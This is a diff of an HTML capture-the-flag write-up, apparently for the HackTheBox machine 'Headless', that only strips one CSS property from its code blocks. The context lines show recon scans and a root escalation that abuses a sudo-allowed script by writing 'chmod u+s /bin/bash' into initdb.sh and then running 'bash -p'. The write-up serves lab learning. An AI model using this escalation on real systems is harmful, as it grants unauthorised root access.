@@ -146,7 +146,7 @@
 <li><a href="#5-user-to-root">Privilege Escalation</a></li>
 </ol>
 <h2 id="1-recon">1. Recon</h2>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>└─$ nmap -sC -sV -oA nmap/initial 10.10.11.8
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>└─$ nmap -sC -sV -oA nmap/initial 10.10.11.8
 </span></span><span style="display:flex;"><span>Nmap scan report <span style="color:#66d9ef">for</span> 10.10.11.8
 </span></span><span style="display:flex;"><span>Host is up <span style="color:#f92672">(</span>0.12s latency<span style="color:#f92672">)</span>.
 </span></span><span style="display:flex;"><span>Not shown: <span style="color:#ae81ff">998</span> closed tcp ports <span style="color:#f92672">(</span>conn-refused<span style="color:#f92672">)</span>
@@ -251,7 +251,7 @@
   alt="Descripción"/>
 </p>
 <p>To understand if other endpoints exist, I start <em>gobuster</em>, finding another endpoint.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>└─$ gobuster dir -u http://headless.htb:5000/ -w /usr/share/wordlists/seclists/Discovery/Web-Content/directory-list-lowercase-2.3-small.txt
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>└─$ gobuster dir -u http://headless.htb:5000/ -w /usr/share/wordlists/seclists/Discovery/Web-Content/directory-list-lowercase-2.3-small.txt
 </span></span><span style="display:flex;"><span><span style="color:#f92672">===============================================================</span>
 </span></span><span style="display:flex;"><span>Gobuster v3.6
 </span></span><span style="display:flex;"><span>by OJ Reeves <span style="color:#f92672">(</span>@TheColonial<span style="color:#f92672">)</span> &amp; Christian Mehlmauer <span style="color:#f92672">(</span>@firefart<span style="color:#f92672">)</span>
@@ -314,7 +314,7 @@
 <p>In <em>/home/dvir</em> there is the user flag.</p>
 <h2 id="5-user-to-root">5. User to ROOT</h2>
 <p>To escalate, we start by running the <em>sudo -l</em> command.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>dvir@headless:~/app$ sudo -l
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>dvir@headless:~/app$ sudo -l
 </span></span><span style="display:flex;"><span>sudo -l
 </span></span><span style="display:flex;"><span>Matching Defaults entries <span style="color:#66d9ef">for</span> dvir on headless:
 </span></span><span style="display:flex;"><span>    env_reset, mail_badpass,
@@ -324,7 +324,7 @@
 </span></span><span style="display:flex;"><span>User dvir may run the following commands on headless:
 </span></span><span style="display:flex;"><span>    <span style="color:#f92672">(</span>ALL<span style="color:#f92672">)</span> NOPASSWD: /usr/bin/syscheck
 </span></span></code></pre></div><p>As you can see, you can run the <em>syscheck</em> command as superuser without knowing the password.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>dvir@headless:~/app$ cat /usr/bin/syscheck
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>dvir@headless:~/app$ cat /usr/bin/syscheck
 </span></span><span style="display:flex;"><span>cat /usr/bin/syscheck
 </span></span><span style="display:flex;"><span><span style="color:#75715e">#!/bin/bash</span>
 </span></span><span style="display:flex;"><span>
@@ -358,7 +358,7 @@
 <li>run <em>syscheck</em> as superuser;</li>
 <li>run <code>bash -p</code>.</li>
 </ul>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>dvir@headless:~/app$ echo <span style="color:#e6db74">&#34;chmod u+s /bin/bash&#34;</span> &gt; initdb.sh
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>dvir@headless:~/app$ echo <span style="color:#e6db74">&#34;chmod u+s /bin/bash&#34;</span> &gt; initdb.sh
 </span></span><span style="display:flex;"><span>echo <span style="color:#e6db74">&#34;chmod u+s /bin/bash&#34;</span> &gt; initdb.sh
 </span></span><span style="display:flex;"><span>dvir@headless:~/app$ chmod +x initdb.sh
 </span></span><span style="display:flex;"><span>chmod +x initdb.sh
